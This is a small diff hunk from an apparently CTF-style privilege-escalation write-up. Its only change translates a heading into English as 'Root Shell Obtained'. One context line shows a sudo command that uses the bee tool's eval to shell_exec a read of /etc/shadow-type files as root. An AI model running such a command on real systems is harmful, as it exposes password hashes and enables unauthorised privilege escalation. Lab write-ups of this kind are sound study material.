@@ -271,7 +271,7 @@ sudo /usr/local/bin/bee --root=/var/www/html eval 'echo shell_exec("cat /etc/sha
 
 <figure><img src="../../../.gitbook/assets/image (649).png" alt=""><figcaption></figcaption></figure>
 
-**Obtention d'un shell root**
+**Root Shell Obtained**
 
 {% code overflow="wrap" %}
 ```bash
